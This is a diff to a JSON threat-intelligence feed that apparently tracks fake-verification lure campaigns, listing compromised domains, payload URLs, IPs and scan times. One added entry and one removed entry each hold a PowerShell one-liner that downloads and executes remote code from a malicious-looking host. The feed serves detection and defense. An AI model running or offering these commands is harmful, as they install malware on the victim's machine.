@@ -1,5 +1,24 @@
 [
   {
+    "UrlDomain": "appraisalservicesaz.com",
+    "DeliveryUrl": [
+      "codes-veri.beer"
+    ],
+    "PayloadUrl": [
+      "https://codes-veri.beer/374a44f4f81119c8"
+    ],
+    "IP": [
+      "162.159.134.42"
+    ],
+    "Related": [],
+    "Payload": "irm 'codes-veri.beer/374a44f4f81119c8'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://codes-veri.beer/374a44f4f81119c8"
+    ],
+    "ReportId": "cmx3pcats04hi0omlx7tbjnew",
+    "ScannedAt": "2026-11-30T20:09:49.806000+00:00"
+  },
+  {
     "UrlDomain": "nkbplaytech.com",
     "DeliveryUrl": [
       "casains.net",
@@ -2987,24 +3006,5 @@
     ],
     "ReportId": "cmx0vgm2l02d70oml0ryzf356",
     "ScannedAt": "2026-11-28T20:37:50.065000+00:00"
-  },
-  {
-    "UrlDomain": "lockpressone.com.br",
-    "DeliveryUrl": [
-      "cfverification.com"
-    ],
-    "PayloadUrl": [
-      "https://cfverification.com/8pchkbdes5/abaa0e2b9cbc0f2d"
-    ],
-    "IP": [
-      "108.167.171.58"
-    ],
-    "Related": [],
-    "Payload": "(irm 'https://cfverification[.]com/8pchkbdes5/abaa0e2b9cbc0f2d')|iex",
-    "ResolvedDownloadUrl": [
-      "https://cfverification.com/8pchkbdes5/abaa0e2b9cbc0f2d"
-    ],
-    "ReportId": "cmx0v30tc027c0oml6hiztb1t",
-    "ScannedAt": "2026-11-28T20:27:16.125000+00:00"
   }
 ]
